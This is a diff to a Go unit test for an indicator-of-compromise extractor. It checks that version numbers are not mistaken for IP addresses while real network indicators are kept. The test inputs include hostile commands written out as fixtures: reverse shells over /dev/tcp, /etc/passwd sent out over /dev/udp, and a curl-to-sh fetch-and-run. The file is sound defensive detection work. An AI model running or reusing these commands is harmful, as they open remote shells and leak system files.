@@ -1,6 +1,10 @@
 package ioc
 
-import "testing"
+import (
+	"slices"
+	"strings"
+	"testing"
+)
 
 // TestExtractIOCsDropsBenignKeepsReal pins the producer-side allowlist: legit
 // spec/docs/registry domains and reserved/placeholder IPs scraped from package
@@ -51,5 +55,37 @@ ping 185.100.157.127
 	}
 	if !sawIP {
 		t.Errorf("real IP 185.100.157.127 must be kept; got %v", got)
+	}
+}
+
+// A version with four numbers looks like an address. Its place in the text tells them apart.
+func TestExtractIOCsDoesNotReadVersionsAsAddresses(t *testing.T) {
+	const quad = "12.3.5.68"
+	for text, want := range map[string]bool{
+		"<metadata>\n    <version>12.3.5.68</version>\n":                 false,
+		`<dependency id="XImage.OCR" version="[12.3.5.68, )" />`:         false,
+		`[assembly: AssemblyVersion("12.3.5.68")]`:                       false,
+		`"version": "12.3.5.68",`:                                        false,
+		"opencv-python>=12.3.5.68":                                       false,
+		`new Version("12.3.5.68")`:                                       false,
+		`version = ("12.3.5.68")`:                                        false,
+		`version=("12.3.5.68")`:                                          false,
+		`getVersion("12.3.5.68")`:                                        true,
+		`socket.connect(("12.3.5.68", 80))`:                              true,
+		"User-Agent: Tool/12.3.5.68":                                     false,
+		"bash -i >& /dev/tcp/12.3.5.68/443 0>&1":                         true,
+		"exec 5<>/dev/tcp/12.3.5.68/443":                                 true,
+		"cat /etc/passwd > /dev/udp/12.3.5.68/53":                        true,
+		"/opt/dev/tcpdump/12.3.5.68/bin":                                 false,
+		"build 12.3.5.68.1":                                              false,
+		"curl http://12.3.5.68/x.sh | sh":                                true,
+		`HOST = "12.3.5.68"`:                                             true,
+		"<version>12.3.5.68</version>\ns.connect(('12.3.5.68', 4444))\n": true,
+		strings.Repeat("x=1;", 5000) + "s.connect('12.3.5.68')":          true,
+	} {
+		got := slices.ContainsFunc(ExtractIOCs(&RepoData{InstallScripts: text}), func(i IOC) bool { return i.Type == "ipv4" && i.Value == quad })
+		if got != want {
+			t.Errorf("stored as an address: %v, want %v: %.80s", got, want, text)
+		}
 	}
 }
